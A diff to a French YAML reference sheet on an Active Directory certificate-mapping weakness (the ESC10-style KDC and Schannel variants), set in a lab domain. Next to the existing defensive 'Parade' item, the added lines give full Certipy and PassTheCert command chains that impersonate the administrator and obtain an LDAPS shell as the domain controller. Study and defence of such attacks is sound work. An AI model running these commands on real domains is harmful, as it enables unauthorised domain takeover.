@@ -50,5 +50,7 @@ sections:
       - "**Parade** : niveau 2 partout, retirer le bit UPN de `CertificateMappingMethods`."
   - titre: Outils
     points:
-      - "`certipy find -stdout` affiche les deux réglages"
-      - "`PassTheCert` / Schannel pour la variante LDAPS"
+
+      - "Variante KDC (`StrongCertificateBindingEnforcement` à 0 ou 1) : comme ESC9 — `certipy account -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -upn administrateur -user pc01 update`, `certipy req -k -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User`, restauration, puis `certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -username administrateur -domain domaine.lab`."
+      - "Variante Schannel (`CertificateMappingMethods` avec 0x4, UPN) : `certipy account -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -upn 'dc01$@domaine.lab' -user pc01 update`, même demande, restauration, puis `certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -ldap-shell` — shell LDAPS en tant que DC."
+      - "`certipy find -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -text -stdout` affiche `StrongCertificateBindingEnforcement` et `CertificateMappingMethods` ; sans Certipy : PassTheCert `PassTheCert.exe --server dc01.domaine.lab --cert-path pc01.pfx --start-tls --whoami`."
